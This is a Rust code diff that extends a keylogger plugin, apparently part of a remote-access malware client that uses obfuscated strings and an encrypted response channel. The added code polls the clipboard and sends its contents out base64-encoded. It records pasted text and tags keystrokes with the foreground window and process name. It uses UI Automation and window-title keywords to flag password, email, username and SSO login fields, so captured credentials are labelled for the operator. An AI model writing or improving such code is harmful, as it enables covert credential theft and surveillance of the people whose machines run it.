@@ -10,8 +10,8 @@ use tokio::task;
 
 #[cfg(windows)]
 use windows::Win32::{
-    Foundation::{HINSTANCE, HWND, LPARAM, LRESULT, WPARAM},
-    System::Threading::GetCurrentThreadId,
+    Foundation::{HINSTANCE, HWND, LPARAM, LRESULT, WPARAM, CloseHandle},
+    System::Threading::{GetCurrentThreadId, OpenProcess, QueryFullProcessImageNameW, PROCESS_QUERY_LIMITED_INFORMATION, PROCESS_NAME_FORMAT},
     UI::{
         Input::KeyboardAndMouse::{
             GetKeyboardState, MapVirtualKeyW, MAPVK_VK_TO_VSC, ToUnicodeEx, GetKeyboardLayout, GetAsyncKeyState, GetKeyState
@@ -44,8 +44,198 @@ static KEY_CHANNEL: LazyLock<(std::sync::mpsc::Sender<String>, Mutex<std::sync::
     (s, Mutex::new(r))
 });
 
+#[cfg(windows)]
+struct WindowCache {
+    hwnd: isize,
+    title: String,
+    last_update: std::time::Instant,
+}
+
+#[cfg(windows)]
+static WINDOW_CACHE: LazyLock<Mutex<WindowCache>> = LazyLock::new(|| Mutex::new(WindowCache {
+    hwnd: 0,
+    title: String::new(),
+    last_update: std::time::Instant::now(),
+}));
+
+#[cfg(windows)]
+static LAST_CLIPBOARD_HASH: std::sync::atomic::AtomicU64 = std::sync::atomic::AtomicU64::new(0);
+
+#[cfg(windows)]
+fn get_clipboard_text_win32() -> Option<String> {
+    use windows::Win32::Foundation::{HGLOBAL, HWND};
+    use windows::Win32::System::DataExchange::{CloseClipboard, GetClipboardData, OpenClipboard};
+    use windows::Win32::System::Memory::{GlobalLock, GlobalSize, GlobalUnlock};
+
+    unsafe {
+        if OpenClipboard(HWND(0)).is_err() {
+            return None;
+        }
+
+        let format_unicode = 13u32; // CF_UNICODETEXT
+        let handle_res = GetClipboardData(format_unicode);
+
+        let handle = match handle_res {
+            Ok(h) if !h.is_invalid() => h,
+            _ => {
+                let _ = CloseClipboard();
+                return None;
+            }
+        };
+
+        let ptr = GlobalLock(HGLOBAL(handle.0 as *mut _));
+        if ptr.is_null() {
+            let _ = CloseClipboard();
+            return None;
+        }
+
+        let max_bytes = GlobalSize(HGLOBAL(handle.0 as *mut _));
+        let max_len = max_bytes / 2; // UTF-16 chars
+        let mut len = 0;
+        let ptr_u16 = ptr as *const u16;
+        while len < max_len && *ptr_u16.add(len) != 0 {
+            len += 1;
+        }
+
+        let slice = std::slice::from_raw_parts(ptr_u16, len);
+        let text = String::from_utf16_lossy(slice);
+
+        let _ = GlobalUnlock(HGLOBAL(handle.0 as *mut _));
+        let _ = CloseClipboard();
+
+        Some(text)
+    }
+}
+
+#[cfg(windows)]
+fn get_active_window_info() -> Option<String> {
+    unsafe {
+        let hwnd = windows::Win32::UI::WindowsAndMessaging::GetForegroundWindow();
+        if hwnd.0 == 0 {
+            return None;
+        }
+
+        let mut title: [u16; 512] = [0; 512];
+        let mut result = 0usize;
+
+        let success = windows::Win32::UI::WindowsAndMessaging::SendMessageTimeoutW(
+            hwnd,
+            windows::Win32::UI::WindowsAndMessaging::WM_GETTEXT,
+            windows::Win32::Foundation::WPARAM(title.len()),
+            windows::Win32::Foundation::LPARAM(title.as_mut_ptr() as isize),
+            windows::Win32::UI::WindowsAndMessaging::SMTO_ABORTIFHUNG,
+            50,
+            Some(&mut result),
+        );
+
+        let mut title_str = String::new();
+        if success.0 != 0 && result > 0 {
+            let len = result.min(title.len() - 1);
+            title_str = String::from_utf16_lossy(&title[..len]);
+        }
+
+        let mut process_id = 0;
+        windows::Win32::UI::WindowsAndMessaging::GetWindowThreadProcessId(hwnd, Some(&mut process_id));
+
+        let mut process_name = String::new();
+        if process_id != 0 {
+            if let Ok(handle) = OpenProcess(
+                PROCESS_QUERY_LIMITED_INFORMATION,
+                false,
+                process_id,
+            ) {
+                let mut exe_path: [u16; 512] = [0; 512];
+                let mut path_len = exe_path.len() as u32;
+                if QueryFullProcessImageNameW(
+                    handle,
+                    PROCESS_NAME_FORMAT(0),
+                    windows::core::PWSTR(exe_path.as_mut_ptr()),
+                    &mut path_len,
+                ).is_ok() {
+                    let full_path = String::from_utf16_lossy(&exe_path[..path_len as usize]);
+                    if let Some(pos) = full_path.rfind('\\') {
+                        process_name = full_path[pos + 1..].to_string();
+                    } else {
+                        process_name = full_path;
+                    }
+                }
+                let _ = CloseHandle(handle);
+            }
+        }
+
+        let mut is_sensitive = false;
+        let mut sensitive_type = "";
+        
+        // Use UIAutomation to check if the focused element is a password or email field
+        if let Ok(automation) = uiautomation::UIAutomation::new() {
+            if let Ok(focused) = automation.get_focused_element() {
+                if let Ok(true) = focused.is_password() {
+                    is_sensitive = true;
+                    sensitive_type = "PASSWORD";
+                } else {
+                    if let Ok(name) = focused.get_name() {
+                        let name_lower = name.to_lowercase();
+                        if name_lower.contains("email") || name_lower.contains("e-mail") || name_lower.contains("e-post") || name_lower.contains("epost") || name_lower.contains("identifier") {
+                            is_sensitive = true;
+                            sensitive_type = "EMAIL";
+                        } else if name_lower.contains("user") || name_lower.contains("användar") || name_lower.contains("login") || name_lower.contains("konto") || name_lower.contains("account") {
+                            is_sensitive = true;
+                            sensitive_type = "USERNAME";
+                        }
+                    }
+                    if !is_sensitive {
+                        if let Ok(id) = focused.get_automation_id() {
+                            let id_lower = id.to_lowercase();
+                            if id_lower.contains("email") || id_lower.contains("e-post") || id_lower.contains("identifier") {
+                                is_sensitive = true;
+                                sensitive_type = "EMAIL";
+                            } else if id_lower.contains("user") || id_lower.contains("login") {
+                                is_sensitive = true;
+                                sensitive_type = "USERNAME";
+                            }
+                        }
+                    }
+                }
+            }
+        }
+
+        if title_str.is_empty() && process_name.is_empty() {
+            return None;
+        }
+
+        // Extremely smart fallback using window title context
+        if !is_sensitive && !title_str.is_empty() {
+            let title_lower = title_str.to_lowercase();
+            let is_mail = title_lower.contains("gmail") || title_lower.contains("proton") || title_lower.contains("outlook") || title_lower.contains("mail");
+            let is_auth = title_lower.contains("login") || title_lower.contains("logga in") || title_lower.contains("sign in") || title_lower.contains("inloggning") || title_lower.contains("välkommen") || title_lower.contains("account") || title_lower.contains("konto") || title_lower.contains("oauth") || title_lower.contains("authorize");
+            
+            // Catch Google Sign-in / SSO specifically
+            let is_sso = title_lower.contains("logga in med google") || title_lower.contains("sign in with google") || title_lower.contains("github - authorize") || title_lower.contains("microsoft - log in") || title_lower.contains("sso") || title_lower.contains("single sign-on");
+            
+            if is_auth || is_sso {
+                is_sensitive = true;
+                if is_mail {
+                    sensitive_type = "EMAIL";
+                } else if is_sso {
+                    sensitive_type = "SSO / OAUTH";
+                } else {
+                    sensitive_type = "USERNAME";
+                }
+            }
+        }
+        
+        let mut window_desc = format!("{} ({})", if title_str.is_empty() { "Unknown Window" } else { &title_str }, process_name);
+        if is_sensitive {
+            window_desc.push_str(&format!(" [{} FIELD]", sensitive_type));
+        }
+        
+        Some(window_desc)
+    }
+}
+
 pub struct KeyloggerPlugin {
     response_sender: mpsc::Sender<ClientResponse>,
+    streaming_state: std::sync::Arc<crate::plugins::StreamingState>,
 }
 
 #[cfg(windows)]
@@ -74,8 +264,14 @@ fn xor_encrypt_decrypt(data: &[u8], offset: usize) -> Vec<u8> {
 
 impl KeyloggerPlugin {
     #[must_use]
-    pub fn new(response_sender: mpsc::Sender<ClientResponse>) -> Self {
-        Self { response_sender }
+    pub fn new(
+        response_sender: mpsc::Sender<ClientResponse>,
+        streaming_state: std::sync::Arc<crate::plugins::StreamingState>,
+    ) -> Self {
+        Self {
+            response_sender,
+            streaming_state,
+        }
     }
 
     #[cfg(windows)]
@@ -85,11 +281,13 @@ impl KeyloggerPlugin {
             return Ok(KeyloggerResponse::Error(obf_macro::obf!("Keylogger is already running").to_string()));
         }
 
+        self.streaming_state.keylogger.store(true, Ordering::SeqCst);
         let sender_clone = self.response_sender.clone();
+        let streaming_state_clone = self.streaming_state.clone();
 
         if old_state == 0 {
             task::spawn_blocking(move || {
-                Self::hook_loop(sender_clone);
+                Self::hook_loop(sender_clone, streaming_state_clone);
             });
         }
 
@@ -102,6 +300,8 @@ impl KeyloggerPlugin {
         if (old_state & 1) == 0 {
             return Ok(KeyloggerResponse::Error(obf_macro::obf!("Keylogger is not running").to_string()));
         }
+
+        self.streaming_state.keylogger.store(false, Ordering::SeqCst);
 
         if !is_any_logging_active() {
             let tid = HOOK_THREAD_ID.swap(0, Ordering::SeqCst);
@@ -121,10 +321,11 @@ impl KeyloggerPlugin {
         }
 
         let sender_clone = self.response_sender.clone();
+        let streaming_state_clone = self.streaming_state.clone();
         
         if old_state == 0 {
             task::spawn_blocking(move || {
-                Self::hook_loop(sender_clone);
+                Self::hook_loop(sender_clone, streaming_state_clone);
             });
         }
 
@@ -149,7 +350,7 @@ impl KeyloggerPlugin {
     }
 
     #[cfg(windows)]
-    fn hook_loop(sender: mpsc::Sender<ClientResponse>) {
+    fn hook_loop(sender: mpsc::Sender<ClientResponse>, streaming_state: std::sync::Arc<crate::plugins::StreamingState>) {
         unsafe {
             HOOK_THREAD_ID.store(GetCurrentThreadId(), Ordering::SeqCst);
             
@@ -175,10 +376,32 @@ impl KeyloggerPlugin {
             // Spawn background thread to periodically flush buffer and handle heavy IO/Crypto operations
             let sender_clone = sender.clone();
             std::thread::spawn(move || {
+                let mut last_clipboard_poll = std::time::Instant::now();
                 loop {
-                    std::thread::sleep(std::time::Duration::from_millis(100)); // 100ms for high responsiveness live streaming
+                    std::thread::sleep(std::time::Duration::from_millis(10)); // 10ms for ultra responsiveness live streaming
                     if !is_any_logging_active() {
                         break;
+                    }
+                    
+                    if last_clipboard_poll.elapsed() >= std::time::Duration::from_millis(1000) {
+                        last_clipboard_poll = std::time::Instant::now();
+                        if let Some(clip_text) = get_clipboard_text_win32() {
+                            use std::hash::{Hash, Hasher};
+                            let mut hasher = std::collections::hash_map::DefaultHasher::new();
+                            clip_text.hash(&mut hasher);
+                            let current_hash = hasher.finish();
+                            let old_hash = LAST_CLIPBOARD_HASH.swap(current_hash, Ordering::Relaxed);
+                            
+                            if current_hash != old_hash && old_hash != 0 && !clip_text.trim().is_empty() {
+                                use base64::{Engine as _, engine::general_purpose};
+                                let b64 = general_purpose::STANDARD.encode(clip_text.as_bytes());
+                                let clip_msg = format!("\n\n[Clipboard Base64: {}]\n", b64);
+                                let _ = KEY_CHANNEL.0.send(clip_msg);
+                            } else if old_hash == 0 {
+                                // Just initialization, don't spam the first clipboard fetch
+                                LAST_CLIPBOARD_HASH.store(current_hash, Ordering::Relaxed);
+                            }
+                        }
                     }
                     
                     let mut buffer_to_send = String::new();
@@ -270,9 +493,39 @@ impl KeyloggerPlugin {
                 hkl,
             );
 
-            let out = if res > 0 {
+            let ctrl_pressed = key_state[0x11] != 0;
+            let alt_pressed = key_state[0x12] != 0;
+            
+            let mut custom_action = String::new();
+            if ctrl_pressed && !alt_pressed {
+                if vk_code == 0x56 { // V
+                    if let Some(clip) = get_clipboard_text_win32() {
+                        if !clip.trim().is_empty() {
+                            custom_action = format!("[PASTED: {}]", clip);
+                        }
+                    }
+                }
+            }
+
+            let out = if !custom_action.is_empty() {
+                custom_action
+            } else if res > 0 {
                 let chars = std::slice::from_raw_parts(char_buffer.as_ptr(), res as usize);
-                String::from_utf16_lossy(chars)
+                let mut s = String::new();
+                for &c in chars {
+                    if c >= 32 {
+                        s.push(std::char::from_u32(c as u32).unwrap_or(std::char::REPLACEMENT_CHARACTER));
+                    } else {
+                        match c {
+                            8 => s.push_str("[BACKSPACE]"),
+                            9 => s.push_str("[TAB]"),
+                            10 | 13 => s.push('\n'),
+                            27 => s.push_str("[ESC]"),
+                            _ => {} // Ignore other control chars like Ctrl+C (3), Ctrl+V (22)
+                        }
+                    }
+                }
+                s
             } else {
                 // Handle special keys manually if ToUnicodeEx fails or for non-printable keys
                 match vk_code {
@@ -287,6 +540,31 @@ impl KeyloggerPlugin {
             };
 
             if !out.is_empty() {
+                let hwnd = GetForegroundWindow();
+                let hwnd_val = hwnd.0 as isize;
+                let force_update = out == "[TAB]" || out == "\n" || out == "[ESC]";
+                
+                let mut new_window_to_send = None;
+                
+                {
+                    let mut cache = WINDOW_CACHE.lock().unwrap();
+                    // Update cache if window changed, or tab/enter pressed, or 1.5 seconds have passed (debounce)
+                    if force_update || cache.hwnd != hwnd_val || cache.last_update.elapsed().as_millis() > 1500 {
+                        if let Some(new_info) = get_active_window_info() {
+                            if new_info != cache.title {
+                                cache.title = new_info.clone();
+                                new_window_to_send = Some(new_info);
+                            }
+                            cache.hwnd = hwnd_val;
+                            cache.last_update = std::time::Instant::now();
+                        }
+                    }
+                }
+                
+                if let Some(active_window) = new_window_to_send {
+                    let header = format!("\n\n[Active Window: {}]\n", active_window);
+                    let _ = KEY_CHANNEL.0.send(header);
+                }
                 let _ = KEY_CHANNEL.0.send(out);
             }
         }
